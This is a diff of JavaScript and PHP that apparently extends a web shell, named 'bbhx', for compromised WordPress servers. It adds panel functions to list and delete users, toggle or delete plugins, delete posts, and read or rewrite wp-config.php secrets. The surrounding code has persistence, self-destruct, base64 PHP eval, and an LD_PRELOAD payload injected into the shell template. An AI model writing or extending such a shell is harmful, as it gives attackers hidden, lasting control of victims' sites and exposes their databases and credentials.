-function loadInfo(){jget(U('info')).then(function(j){if(!j.ok){$('iout').textContent='ERR '+j.error;return}$('iout').textContent=JSON.stringify(j.info,null,2);var i=j.info;$('hdrinfo').textContent='PHP '+i.php+' | '+i.user+' | WP '+(i.wp_version||'?')+' | DB '+(i.db_name||'?');$('dbinfo').textContent='DB: '+(i.db_name||'?')+' @ '+(i.db_host||'?')+' user='+(i.db_user||'?')+' prefix='+(i.table_prefix||'?')})}
+function loadInfo(){jget(U('info')).then(function(j){if(!j.ok){$('iout').textContent='ERR '+j.error;return}$('iout').textContent=JSON.stringify(j.info,null,2);var i=j.info;$('hdrinfo').textContent='PHP '+i.php+' | '+i.user+' | WP '+(i.wp_version||'?')+' | DB '+(i.db_name||'?')+' | sh v'+(i.shell_version||'?')+' '+(i.exec_engine||'-');$('dbinfo').textContent='DB: '+(i.db_name||'?')+' @ '+(i.db_host||'?')+' user='+(i.db_user||'?')+' prefix='+(i.table_prefix||'?')})}
 $('iref').onclick=loadInfo;
 $('ipersist').onclick=function(){fetch(U('persist')).then(function(r){return r.json()}).then(function(j){alert(j.ok?'persist OK:\n'+j.path+'\nURL: '+j.url:'ERR '+j.error)})};
 $('iself').onclick=function(){if(!confirm('Hapus file shell ini?'))return;fetch(U('selfdestruct')+'&confirm=1').then(function(r){return r.json()}).then(function(j){alert(j.ok?'deleted':'ERR '+j.error)})};
-jget(U('info')).then(function(j){if(j&&j.ok){var i=j.info;$('tcwd').value=i.cwd||'';$('hdrinfo').textContent='PHP '+i.php+' | '+i.user+' | WP '+(i.wp_version||'?')+' | DB '+(i.db_name||'?');$('dbinfo').textContent='DB: '+(i.db_name||'?')+' @ '+(i.db_host||'?')+' user='+(i.db_user||'?')+' prefix='+(i.table_prefix||'?')}}).catch(function(){});
+jget(U('info')).then(function(j){if(j&&j.ok){var i=j.info;$('tcwd').value=i.cwd||'';$('hdrinfo').textContent='PHP '+i.php+' | '+i.user+' | WP '+(i.wp_version||'?')+' | DB '+(i.db_name||'?')+' | sh v'+(i.shell_version||'?')+' '+(i.exec_engine||'-');$('dbinfo').textContent='DB: '+(i.db_name||'?')+' @ '+(i.db_host||'?')+' user='+(i.db_user||'?')+' prefix='+(i.table_prefix||'?')}}).catch(function(){});
+var curWp='';
+function wpMsg(t,c){var o=$('wpout');o.textContent=t;o.className=c||''}
+function wpShow(cols,rows){var h='<tr>';for(var i=0;i<cols.length;i++)h+='<th>'+esc(cols[i])+'</th>';h+='</tr>';$('wphead').innerHTML=h;$('wpbody').innerHTML=rows.join('');$('wptable').style.display=rows.length?'block':'none'}
+function wpFail(j){wpMsg('ERR '+(j&&j.error?j.error:'gagal'),'err')}
+function loadWp(kind){
+ curWp=kind;$('wpcfgbox').style.display=kind==='config'?'block':'none';
+ if(kind==='users'){jget(U('wpusers')).then(function(j){if(!j.ok)return wpFail(j);wpMsg(j.count+' user(s)','ok');wpShow(['ID','LOGIN','EMAIL','ROLES',''],j.items.map(function(u){return '<tr><td>'+u.id+'</td><td>'+esc(u.login)+'</td><td>'+esc(u.email)+'</td><td>'+esc((u.roles||[]).join(','))+'</td><td><a href="#" data-wp="deluser" data-login="'+esc(u.login)+'">del</a></td></tr>'}))})}
+ else if(kind==='plugins'){jget(U('wpplugins')).then(function(j){if(!j.ok)return wpFail(j);wpMsg(j.count+' plugin(s) — * = aktif','ok');wpShow(['A','NAME','VERSION','FILE',''],j.items.map(function(p){return '<tr><td>'+(p.active?'*':'')+'</td><td>'+esc(p.name)+'</td><td>'+esc(p.version)+'</td><td>'+esc(p.file)+'</td><td><a href="#" data-wp="'+(p.active?'plugoff':'plugon')+'" data-file="'+esc(p.file)+'">'+(p.active?'off':'on')+'</a> <a href="#" data-wp="plugdel" data-file="'+esc(p.file)+'">del</a></td></tr>'}))})}
+ else if(kind==='themes'){jget(U('wpthemes')).then(function(j){if(!j.ok)return wpFail(j);wpMsg(j.count+' theme(s), aktif: '+j.current,'ok');wpShow(['SLUG','NAME','VERSION','AKTIF'],j.items.map(function(t){return '<tr><td>'+esc(t.slug)+'</td><td>'+esc(t.name)+'</td><td>'+esc(t.version)+'</td><td>'+(t.active?'*':'')+'</td></tr>'}))})}
+ else if(kind==='posts'){jget(U('wpposts')+'&type='+encodeURIComponent($('wp_type').value)+'&status='+encodeURIComponent($('wp_status').value)+'&q='+encodeURIComponent($('wp_q').value)).then(function(j){if(!j.ok)return wpFail(j);wpMsg(j.count+' post(s)','ok');wpShow(['ID','TITLE','TYPE','STATUS','DATE',''],j.items.map(function(p){return '<tr><td>'+p.id+'</td><td>'+esc(p.title)+'</td><td>'+esc(p.type)+'</td><td>'+esc(p.status)+'</td><td>'+esc(p.date)+'</td><td><a href="#" data-wp="postdel" data-id="'+p.id+'">del</a></td></tr>'}))})}
+ else if(kind==='config'){jget(U('wpconfig')).then(function(j){if(!j.ok)return wpFail(j);wpMsg(j.path+' | writable='+(j.writable?1:0)+' | backup='+(j.backup?1:0)+' | prefix='+j.table_prefix,'ok');var rows=[];for(var k in j.defines){if(Object.prototype.hasOwnProperty.call(j.defines,k))rows.push('<tr><td>'+esc(k)+'</td><td>'+esc(j.defines[k])+'</td></tr>')}wpShow(['DEFINE','VALUE'],rows)})}
+}
+$('wpu').onclick=function(){loadWp('users')};$('wpp').onclick=function(){loadWp('plugins')};$('wpt').onclick=function(){loadWp('themes')};$('wppo').onclick=function(){loadWp('posts')};$('wpc').onclick=function(){loadWp('config')};$('wp_load').onclick=function(){loadWp('posts')};
+$('wptable').onclick=function(e){var el=e.target;if(!el.getAttribute)return;var a=el.getAttribute('data-wp');if(!a)return;e.preventDefault();
+ var done=function(j){if(!j.ok)alert('ERR '+j.error);loadWp(curWp)};
+ if(a==='deluser'){if(!confirm('Hapus user '+el.getAttribute('data-login')+' ?'))return;fetch(U('wpuserdel')+'&login='+encodeURIComponent(el.getAttribute('data-login'))).then(function(r){return r.json()}).then(done)}
+ else if(a==='plugon'||a==='plugoff'){fetch(U('wpplugin')+'&op='+(a==='plugon'?'activate':'deactivate')+'&file='+encodeURIComponent(el.getAttribute('data-file'))).then(function(r){return r.json()}).then(done)}
+ else if(a==='plugdel'){if(!confirm('Hapus plugin '+el.getAttribute('data-file')+' ?'))return;fetch(U('wpplugin')+'&op=delete&file='+encodeURIComponent(el.getAttribute('data-file'))).then(function(r){return r.json()}).then(done)}
+ else if(a==='postdel'){if(!confirm('Hapus post #'+el.getAttribute('data-id')+' ?'))return;fetch(U('wppost')+'&op=delete&id='+encodeURIComponent(el.getAttribute('data-id'))).then(function(r){return r.json()}).then(done)}
+};
+$('wpcset').onclick=function(){var k=$('wpck').value,v=$('wpcv').value;if(!k)return;fetch(U('wpconfig'),{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:qs({set:k,val:v})}).then(function(r){return r.json()}).then(function(j){alert(j.ok?'OK '+j.action+' '+j.key+' (backup: '+j.backup+')':'ERR '+j.error);loadWp('config')})};
+$('wpcrest').onclick=function(){if(!confirm('Restore wp-config.php dari backup .bbhx-bak ?'))return;fetch(U('wpconfig')+'&restore=1').then(function(r){return r.json()}).then(function(j){alert(j.ok?'restored':'ERR '+j.error);loadWp('config')})};
 loadDir('');
 })();
 </script>
@@ -710,6 +1050,41 @@ HTML;
         $r = bbhx_s_wpcli(bbhx_s_p('c'));
         bbhx_s_json($r, !empty($r['ok']) ? 200 : 400);
     }
+    if ($act === 'wpusers') {
+        $r = bbhx_s_wpusers();
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 500);
+    }
+    if ($act === 'wpuserdel') {
+        $r = bbhx_s_wpdeluser(bbhx_s_p('login'), (int) bbhx_s_p('id'), (int) bbhx_s_p('reassign'));
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 400);
+    }
+    if ($act === 'wpplugin') {
+        $r = bbhx_s_wpplugin(bbhx_s_p('op'), bbhx_s_p('file'), bbhx_s_p('zip'));
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 400);
+    }
+    if ($act === 'wpthemes') {
+        $r = bbhx_s_wpthemes();
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 500);
+    }
+    if ($act === 'wpposts') {
+        $r = bbhx_s_wpposts(bbhx_s_p('type'), bbhx_s_p('status'), (int) bbhx_s_p('n'), bbhx_s_p('q'));
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 500);
+    }
+    if ($act === 'wppost') {
+        $a = [];
+        foreach (['title', 'content', 'status', 'type', 'force'] as $k) {
+            if (isset($_GET[$k]) || isset($_POST[$k])) $a[$k] = bbhx_s_p($k);
+        }
+        if (isset($_GET['id']) || isset($_POST['id'])) $a['id'] = (int) bbhx_s_p('id');
+        $r = bbhx_s_wppost(bbhx_s_p('op'), $a);
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 400);
+    }
+    if ($act === 'wpconfig') {
+        if (bbhx_s_p('restore') === '1') $r = bbhx_s_wpconfig_restore();
+        elseif (isset($_GET['set']) || isset($_POST['set'])) $r = bbhx_s_wpconfig_set(bbhx_s_p('set'), bbhx_s_p('val'));
+        else $r = bbhx_s_wpconfig_get();
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 400);
+    }
     if ($act === 'php' || $act === 'eval') {
         $c = bbhx_s_p('c');
         $code = base64_decode($c, true);
@@ -754,7 +1129,8 @@ HTML;
     exit;
 }
 PHP;
-    return str_replace('__BBHX_KEY__', str_replace(["'", '\\'], '', (string) $key), $code);
+    $key = str_replace(["'", '\\'], '', (string) $key);
+    return str_replace(['__BBHX_KEY__', '__BBHX_LDP__'], [$key, shell_ldpreload_b64()], $code);
 }
 
 /** URL endpoint aksi shell v2/v3: <shell>?bbhx=<action>&k=v... (param kosong dilewati). */
